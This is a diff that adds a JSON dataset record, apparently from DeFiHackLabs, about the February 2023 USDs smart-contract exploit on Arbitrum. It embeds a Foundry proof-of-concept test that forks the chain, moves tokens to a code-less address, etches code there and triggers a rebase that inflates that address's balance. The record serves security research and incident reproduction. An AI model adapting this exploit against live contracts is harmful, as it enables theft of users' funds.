@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20230201_usds",
+  "slug": "usds_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "USDs",
+  "attack_date": "2023-02-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "USDs - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"forge-std/console.sol\";\n\n// @Analysis\n// https://twitter.com/danielvf/status/1621965412832350208\n// https://medium.com/sperax/usds-feb-3-exploit-report-from-engineering-team-9f0fd3cef00c\n// @TX\n// https://arbiscan.io/tx/0xfaf84cabc3e1b0cf1ff1738dace1b2810f42d98baeea17b146ae032f0bdf82d5\n\ninterface USDs {\n    function balanceOf(\n        address _account\n    ) external returns (uint256);\n    function mint(address _account, uint256 _amount) external;\n    function transfer(address to, uint256 amount) external returns (bool);\n    function vaultAddress() external returns (address);\n}\n\ncontract USDsTest is Test {\n    USDs usds = USDs(0xD74f5255D557944cf7Dd0E45FF521520002D5748);\n    address ATTACKER_CONTRACT = address(0xdeadbeef);\n\n    function setUp() public {\n        vm.createSelectFork(\"arbitrum\", 57_803_529);\n\n        vm.label(address(usds), \"USDs\");\n        vm.label(0x97A7E6Cf949114Fe4711018485D757b9c4962307, \"USDsImpl\");\n        vm.label(ATTACKER_CONTRACT, \"AttackerContract\");\n        vm.label(address(this), \"AttackerAddress\");\n\n        vm.prank(usds.vaultAddress());\n        usds.mint(address(this), 11e18);\n    }\n\n    function testExploit() public {\n        usds.transfer(ATTACKER_CONTRACT, 11e18);\n\n        // Etch code. In the real hack this was a Gnosis Safe being deployed\n        vm.etch(ATTACKER_CONTRACT, bytes(\"code\"));\n\n        // Trigger balance recalculation\n        vm.prank(ATTACKER_CONTRACT);\n        usds.transfer(address(this), 1);\n\n        console.log(\"Attacker Contract balance after: \", usds.balanceOf(ATTACKER_CONTRACT));\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-02/USDs_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://arbiscan.io/tx/0xfaf84cabc3e1b0cf1ff1738dace1b2810f42d98baeea17b146ae032f0bdf82d5",
+      "https://medium.com/sperax/usds-feb-3-exploit-report-from-engineering-team-9f0fd3cef00c",
+      "https://twitter.com/danielvf/status/1621965412832350208"
+    ]
+  }
+}
